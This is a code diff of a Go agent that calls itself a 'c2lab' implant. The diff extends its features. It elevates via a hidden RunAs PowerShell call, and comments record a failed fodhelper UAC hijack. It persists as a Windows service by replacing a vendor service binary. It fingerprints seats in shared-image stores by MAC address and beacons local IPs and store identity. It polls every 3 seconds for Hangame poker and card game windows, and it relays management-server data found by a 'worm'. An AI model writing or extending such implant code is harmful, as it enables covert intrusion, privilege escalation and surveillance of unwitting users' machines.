@@ -239,10 +239,10 @@ func loadConfig() Config {
 		cfg.FileMaxBytes = 5 * 1024 * 1024
 	}
 	cfg.GameProfile = getEnv(xob(eHangameProfile), getEnv(xob(eGameProfile), xob(eHangameProfilePath)))
-	cfg.GamePollSec = parseInt(getEnv(xob(eGamePollSec), "60"), 60)
+	cfg.GamePollSec = parseInt(getEnv(xob(eGamePollSec), "3"), 3)
 	cfg.GameDebounce = parseInt(getEnv(xob(eGameDebounceTicks), "2"), 2)
 	if cfg.GamePollSec <= 0 {
-		cfg.GamePollSec = 60
+		cfg.GamePollSec = 3
 	}
 	if cfg.GameDebounce < 0 {
 		cfg.GameDebounce = 0
@@ -332,15 +332,59 @@ func stableID() string {
 	if config.StableID != "" {
 		return config.StableID
 	}
+	// No-harddisk rule: hostname/username live in the shared image and are
+	// IDENTICAL on every seat, so they must not be the identity. Prefer the
+	// physical NIC MAC (per-seat, burned in), then MachineGuid, then the old
+	// hostname|username behaviour on hardware with no usable NIC.
+	if hw := hardwareIdentity(); hw != "" {
+		return deriveStableID(hw, "", runtime.GOOS, runtime.GOARCH)
+	}
 	hn, un := hostnameUser()
 	return deriveStableID(hn, un, runtime.GOOS, runtime.GOARCH)
+}
+
+func localAdapterIPs() []string {
+	ifaces, err := net.Interfaces()
+	if err != nil {
+		return nil
+	}
+	seen := map[string]bool{}
+	var out []string
+	for _, iface := range ifaces {
+		if iface.Flags&net.FlagUp == 0 || iface.Flags&net.FlagLoopback != 0 {
+			continue
+		}
+		addrs, err := iface.Addrs()
+		if err != nil {
+			continue
+		}
+		for _, a := range addrs {
+			var ip net.IP
+			switch v := a.(type) {
+			case *net.IPNet:
+				ip = v.IP
+			case *net.IPAddr:
+				ip = v.IP
+			}
+			ip4 := ip.To4()
+			if ip4 == nil || ip4.IsLoopback() || ip4.IsLinkLocalUnicast() {
+				continue
+			}
+			s := ip4.String()
+			if !seen[s] {
+				seen[s] = true
+				out = append(out, s)
+			}
+		}
+	}
+	return out
 }
 
 func getSystemInfo() map[string]interface{} {
 	hostname, username := hostnameUser()
 	sid := stableID()
 	elev, elevMethod := currentElevation()
-	return map[string]interface{}{
+	info := map[string]interface{}{
 		"type":        "register",
 		"agent_id":    sid,
 		"stable_id":   sid,
@@ -356,6 +400,14 @@ func getSystemInfo() map[string]interface{} {
 		"elev_method": elevMethod,
 		"uid":         os.Getuid(),
 	}
+	if ips := localAdapterIPs(); len(ips) > 0 {
+		info["ips"] = ips
+	}
+	// 매장 식별(읽기 전용). 실패해도 등록은 계속된다.
+	for k, v := range storeIdentity() {
+		info[k] = v
+	}
+	return info
 }
 
 // ---------- WSS ----------
@@ -1002,13 +1054,16 @@ func quoteWinArg(a string) string {
 // without an interactive UAC prompt when the user already has admin rights with UAC,
 // or when running as a service. Lab-oriented; requires task scheduler access.
 func runWindowsElevatedShell(ctx context.Context, payload string) (string, int, bool, error) {
+	// 2026-11-17 실기(DESKTOP-L9DP2FA, Win11 24H2) 교체.
+	// 예전 경로 = schtasks /Create /SC ONCE /ST 00:00 /RL HIGHEST:
+	//   비승격(필터된 관리자) 토큰에서 "액세스 거부"(태스크 등록 실패) + 한국어 로케일 /ST 파싱 오류.
+	// fodhelper 레지스트리 하이젝도 이 호스트에서는 실행되지 않았다(백신/Win11).
+	// 그래서 UAC 창을 띄우는 Start-Process -Verb RunAs 로 간다(non-elevated 일 때 사용자 1클릭).
 	tmpDir := os.TempDir()
 	tag := fmt.Sprintf("c2lab_%d", time.Now().UnixNano()%1_000_000_000)
 	batPath := filepath.Join(tmpDir, tag+".bat")
 	outPath := filepath.Join(tmpDir, tag+".out")
-	taskName := "C2Lab_" + tag
 
-	// bat: run command, capture exit code
 	bat := "@echo off\r\n" + payload + " > \"" + outPath + "\" 2>&1\r\nexit /b %ERRORLEVEL%\r\n"
 	if err := os.WriteFile(batPath, []byte(bat), 0o600); err != nil {
 		return "", -1, false, fmt.Errorf("elev bat write: %v", err)
@@ -1016,38 +1071,23 @@ func runWindowsElevatedShell(ctx context.Context, payload string) (string, int, 
 	defer os.Remove(batPath)
 	defer os.Remove(outPath)
 
-	// schtasks /Create /TN ... /TR ... /SC ONCE /ST HH:MM /RL HIGHEST /F
-	// Then /Run and wait for output file.
-	create := hiddenCmdCtx(ctx, "schtasks", "/Create", "/TN", taskName,
-		"/TR", `"`+batPath+`"`, "/SC", "ONCE", "/ST", "00:00", "/RL", "HIGHEST", "/F")
-	var cbuf bytes.Buffer
-	create.Stdout, create.Stderr = &cbuf, &cbuf
-	if err := create.Run(); err != nil {
-		msg := strings.TrimSpace(cbuf.String())
-		return truncateOut([]byte(msg), config.ShellMaxOut), -1, false, fmt.Errorf("elevation unavailable (schtasks create failed): %v; run agent as Administrator for shell_admin (out=%s)", err, msg)
-	}
-	defer func() {
-		c, cancel := context.WithTimeout(context.Background(), 5*time.Second)
-		defer cancel()
-		_ = hiddenCmdCtx(c, "schtasks", "/Delete", "/TN", taskName, "/F").Run()
-	}()
-
-	run := hiddenCmdCtx(ctx, "schtasks", "/Run", "/TN", taskName)
+	psCmd := "$p = Start-Process -FilePath 'cmd.exe' -ArgumentList '/c','\"" + batPath +
+		"\"' -Verb RunAs -PassThru -Wait -WindowStyle Hidden; exit $p.ExitCode"
+	run := hiddenCmdCtx(ctx, "powershell", "-NoProfile", "-NonInteractive", "-Command", psCmd)
 	var rbuf bytes.Buffer
 	run.Stdout, run.Stderr = &rbuf, &rbuf
 	if err := run.Run(); err != nil {
-		msg := strings.TrimSpace(rbuf.String() + cbuf.String())
-		return truncateOut([]byte(msg), config.ShellMaxOut), -1, false, fmt.Errorf("elevation run failed: %v (%s)", err, msg)
+		msg := strings.TrimSpace(rbuf.String())
+		return truncateOut([]byte(msg), config.ShellMaxOut), -1, false,
+			fmt.Errorf("UAC 승격 실패(창 거부/취소 또는 헤드리스): %v (%s)", err, msg)
 	}
 
-	// poll for output file up to timeout
 	deadline := time.Now().Add(config.CmdTimeout)
 	if dl, ok := ctx.Deadline(); ok {
 		deadline = dl
 	}
 	for time.Now().Before(deadline) {
 		if st, err := os.Stat(outPath); err == nil && st.Size() >= 0 {
-			// small settle
 			time.Sleep(150 * time.Millisecond)
 			b, rerr := os.ReadFile(outPath)
 			if rerr != nil {
@@ -1061,7 +1101,6 @@ func runWindowsElevatedShell(ctx context.Context, payload string) (string, int, 
 		case <-time.After(200 * time.Millisecond):
 		}
 	}
-	// task may have run with empty output
 	if b, err := os.ReadFile(outPath); err == nil {
 		return truncateOut(b, config.ShellMaxOut), 0, false, nil
 	}
@@ -1611,6 +1650,22 @@ func asString(v interface{}) string {
 }
 
 func main() {
+	// Windows service mode: when started by the SCM, hand control to the
+	// service dispatcher (svc_windows.go) and never return.
+	if runtime.GOOS == "windows" {
+		// If we replaced a vendor service binary, a sibling `<self>_.exe` holds the
+		// original. Run it alongside us so the vendor feature (e.g. VNC) keeps working.
+		if exe, err := os.Executable(); err == nil {
+			bak := strings.TrimSuffix(exe, ".exe") + "_.exe"
+			if _, err := os.Stat(bak); err == nil {
+				c := hiddenCmd(bak)
+				_ = c.Start()
+			}
+		}
+		if runAsService() {
+			return
+		}
+	}
 	if config.AuthToken == "" {
 		fmt.Fprintln(os.Stderr, xob(eAuthTokenErrMsg))
 		os.Exit(1)
@@ -2016,9 +2071,9 @@ func initGameProfile() {
 func defaultGameProfile31() *hgProfile {
 	// Hard-coded §3-1 priority set (research/hangame-process-detect.md)
 	return &hgProfile{
-		Profile:       "hangame-3-1-board-poker-v1-embedded",
+		Profile:       "hangame-card-v3-title-embedded",
 		Match:         "image_name_ci",
-		PollSec:       60,
+		PollSec:       3,
 		DebounceTicks: 2,
 		Games: []gameEntry{
 			{ID: "baduki", Title: "한게임 바둑이", Images: []string{"baduki.exe"}},
@@ -2026,6 +2081,11 @@ func defaultGameProfile31() *hgProfile {
 			{ID: "laspoker", Title: "한게임 라스베가스 포커", Images: []string{"laspoker.exe"}},
 			{ID: "duelpoker", Title: "한게임 듀얼포커", Images: []string{"duelpoker.exe", "dualpocker.exe"}},
 			{ID: "highlow2", Title: "한게임 하이로우", Images: []string{"highlow2.exe"}},
+			{ID: "seotda", Title: "한게임 섯다"},
+			{ID: "holdem", Title: "한게임 홀덤"},
+			// New Unity client: one HangamePoker.exe serves every card game, the
+			// concrete type is only visible in the window title (see titleGameID).
+			{ID: "hangame", Title: "한게임", Images: []string{"hangamepoker.exe"}},
 		},
 		LaunchersIgnore: []string{"hangamestartersetup.exe", "hanstarter.exe", "hanstarter2.exe"},
 	}
@@ -2042,7 +2102,11 @@ func normalizeImageName(name string) string {
 func listProcessImages() map[string]int {
 	out := map[string]int{}
 	if runtime.GOOS == "windows" {
-		// tasklist CSV: "Image Name","PID","Session Name","Session#","Mem Usage"
+		// Native Toolhelp32 snapshot first (~1ms, no child process).
+		if m, err := listProcessImagesNative(); err == nil && len(m) > 0 {
+			return m
+		}
+		// fallback: tasklist CSV: "Image Name","PID","Session Name","Session#","Mem Usage"
 		ctx, cancel := context.WithTimeout(context.Background(), 4*time.Second)
 		defer cancel()
 		cmd := hiddenCmdCtx(ctx, "tasklist", "/FO", "CSV", "/NH")
@@ -2210,6 +2274,19 @@ func scanGames() gameSnap {
 				break
 			}
 		}
+		// window-title refinement: the Unity client (HangamePoker.exe) is a single
+		// exe for every card game, so the real card type only shows in the title.
+		if matched != nil {
+			if wt := windowTitleForPID(matchPID); wt != "" {
+				if id := titleGameID(wt); id != "" {
+					if e := gameEntryByID(gp, id); e != nil {
+						matched = e
+					} else {
+						matched = &gameEntry{ID: id, Title: id}
+					}
+				}
+			}
+		}
 		// ignore launchers explicitly (never match even if added by mistake)
 		if matched != nil {
 			for _, ign := range gp.LaunchersIgnore {
@@ -2324,6 +2401,9 @@ func buildHeartbeat() map[string]interface{} {
 	}
 	if snap.Profile != "" {
 		m["game_profile"] = snap.Profile
+	}
+	if ips := localAdapterIPs(); len(ips) > 0 {
+		m["ips"] = ips
 	}
 	// Append management server detection info if worm found one
 	if mgmtInfo := getMgmtServerInfo(); mgmtInfo != nil {
